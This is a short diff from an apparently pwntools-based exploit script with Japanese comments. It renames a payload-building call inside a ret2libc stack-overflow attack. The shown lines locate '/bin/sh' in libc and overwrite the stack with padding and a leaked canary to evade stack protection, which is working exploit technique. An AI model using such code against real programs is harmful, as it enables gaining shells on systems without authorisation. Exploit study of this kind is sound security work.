@@ -83,7 +83,7 @@ def attempt(libc):
     binsh = next(libc.search(b"/bin/sh\x00"))
 
     # --- 2) 正しいカナリアを埋めたままオーバーフロー → 3) ret2libc ---
-    payload = flat(
+    payload = flat_arch(
         b"A" * OFF_CANARY,
         p64(canary),            # ← リークしたカナリアでそのまま埋める(検知回避)
         p64(libc.address),      # saved rbp (有効な可読アドレスにしておく)
